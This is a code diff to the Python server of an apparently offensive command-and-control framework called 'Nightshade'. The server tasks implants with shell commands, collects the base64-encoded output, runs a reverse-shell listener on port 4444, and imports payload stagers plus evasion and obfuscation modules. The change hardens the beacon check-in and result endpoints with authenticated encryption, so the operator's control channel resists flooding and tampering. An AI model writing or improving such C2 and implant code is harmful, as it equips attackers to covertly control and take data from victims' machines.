@@ -21,6 +21,11 @@ from collections import OrderedDict
 from flask import Flask, request, send_file, jsonify, abort, Response
 
 from core.crypto import NightshadeCrypto
+from core.transport import (
+    NightshadeTransport,
+    TransportError,
+    LegacyEnvelopeError,
+)
 from core.evasion import EvasionGenerator
 from core.obfuscation import PSObfuscator
 from payloads.stager import Stage0Generator, Stage1Generator, Stage2Generator
@@ -45,6 +50,7 @@ class C:
 app = Flask(__name__)
 
 CRYPTO: Optional[NightshadeCrypto] = None
+TRANSPORT: Optional[NightshadeTransport] = None
 MANAGER: SessionManager = SessionManager()
 REVERSE_SHELL_PORT = 4444
 _reverse_shell_server: Optional[socket.socket] = None
@@ -472,26 +478,37 @@ def c2_checkin():
     ip = request.remote_addr or "0.0.0.0"
     data = request.get_data(as_text=True)
 
-    msg = parse_message(CRYPTO, data) if CRYPTO else None
-    checkin_count = msg.get("seq", 0) if msg else 0
+    # F-15: the beacon must authenticate before it can create or mutate a
+    # session. Previously an unauthenticated POST with any X-Session-ID was
+    # accepted with HTTP 200, which let anyone flood the session table.
+    try:
+        if TRANSPORT is None:
+            raise TransportError("server started without a transport key")
+        msg = json.loads(TRANSPORT.decrypt(data))
+    except LegacyEnvelopeError:
+        _log_request(ip, request.headers.get("User-Agent", ""), "/c2/checkin", "REJECTED", "LEGACY")
+        return jsonify({"error": "unsupported envelope"}), 415
+    except (TransportError, json.JSONDecodeError):
+        _log_request(ip, request.headers.get("User-Agent", ""), "/c2/checkin", "REJECTED", "AUTH")
+        return jsonify({"error": "authentication failed"}), 401
 
-    session = MANAGER.register_session(session_id, ip)
+    checkin_count = msg.get("seq", 0)
+    hostname = msg.get("hostname", "")
+    username = msg.get("username", "")
 
-    if msg:
-        hostname = msg.get("hostname", "")
-        username = msg.get("username", "")
-        if hostname:
-            MANAGER.update_session_metadata(session_id, hostname=hostname, username=username)
-            _log_session(session_id, ip, hostname, username)
-            print(f" {C.G}[+] Checkin: {hostname}\\{username} [{session_id[:8]}..] ({checkin_count}){C.RS}")
-        else:
-            print(f" {C.G}[+] Checkin: {ip} [{session_id[:8]}..] ({checkin_count}){C.RS}")
+    MANAGER.register_session(session_id, ip)
+    if hostname:
+        MANAGER.update_session_metadata(session_id, hostname=hostname, username=username)
+        _log_session(session_id, ip, hostname, username)
+        print(f" {C.G}[+] Checkin: {hostname}\\{username} [{session_id[:8]}..] ({checkin_count}){C.RS}")
+    else:
+        print(f" {C.G}[+] Checkin: {ip} [{session_id[:8]}..] ({checkin_count}){C.RS}")
 
     task = MANAGER.pop_task(session_id)
     if task:
-        reply = CRYPTO.encrypt(json.dumps({"type": "task", "task_id": task.task_id, "command": task.command}))
+        reply = TRANSPORT.encrypt(json.dumps({"type": "task", "task_id": task.task_id, "command": task.command}))
     else:
-        reply = CRYPTO.encrypt(json.dumps({"type": "noop"})) if CRYPTO else "noop"
+        reply = TRANSPORT.encrypt(json.dumps({"type": "noop"}))
 
     return reply, 200, {"Content-Type": "text/plain"}
 
@@ -503,18 +520,32 @@ def c2_result():
         return jsonify({"error": "no session"}), 400
 
     data = request.get_data(as_text=True)
-    msg = parse_message(CRYPTO, data) if CRYPTO else None
 
-    if msg and msg.get("type") == "result":
-        task_id = msg.get("task_id", "unknown")
-        result = msg.get("result", "")
-        status = msg.get("status", "success")
-        MANAGER.complete_task(session_id, result)
-        _log_cmd(session_id, f"task:{task_id[:16]}", result[:200], status)
-        print(f" {C.Y}[+] Result [{session_id[:8]}../{task_id[:8]}]: {result[:100]}{C.RS}")
-        return jsonify({"status": "ok"})
+    try:
+        if TRANSPORT is None:
+            raise TransportError("server started without a transport key")
+        msg = json.loads(TRANSPORT.decrypt(data))
+    except LegacyEnvelopeError:
+        return jsonify({"error": "unsupported envelope"}), 415
+    except (TransportError, json.JSONDecodeError):
+        return jsonify({"error": "authentication failed"}), 401
 
-    return jsonify({"error": "invalid"}), 400
+    if msg.get("type") != "result":
+        return jsonify({"error": "invalid message type"}), 400
+
+    task_id = msg.get("task_id", "unknown")
+    # The implant base64-encodes shell output so arbitrary bytes survive JSON.
+    result = msg.get("result", "")
+    try:
+        result = base64.b64decode(result).decode("utf-8", errors="replace")
+    except Exception:
+        pass
+    status = msg.get("status", "success")
+
+    MANAGER.complete_task(session_id, result)
+    _log_cmd(session_id, f"task:{task_id[:16]}", result[:200], status)
+    print(f" {C.Y}[+] Result [{session_id[:8]}../{task_id[:8]}]: {result[:100]}{C.RS}")
+    return jsonify({"status": "ok"})
 
 
 @app.route("/c2/command", methods=["POST"])
@@ -663,8 +694,9 @@ def run_server(
     cert_path: str = "",
     key_path: str = "",
 ):
-    global CRYPTO
+    global CRYPTO, TRANSPORT
     CRYPTO = crypto
+    TRANSPORT = NightshadeTransport(crypto._passphrase) if crypto else None
     _init_db()
     start_reverse_shell_handler()
 
@@ -675,7 +707,7 @@ def run_server(
     print(f" {C.H}{C.BD}Server Configuration:{C.RS}")
     print(f"   Staging + C2 : {protocol}://{host}:{port}")
     print(f"   Reverse shell: 0.0.0.0:{REVERSE_SHELL_PORT}")
-    print(f"   Encryption   : AES-256-GCM")
+    print(f"   Transport    : NSC4 (AES-256-CBC + HMAC-SHA256)")
     print(f"   TLS          : {'Enabled' if tls else 'Disabled'}")
     if tls:
         print(f"   Cert         : {cert_path}")
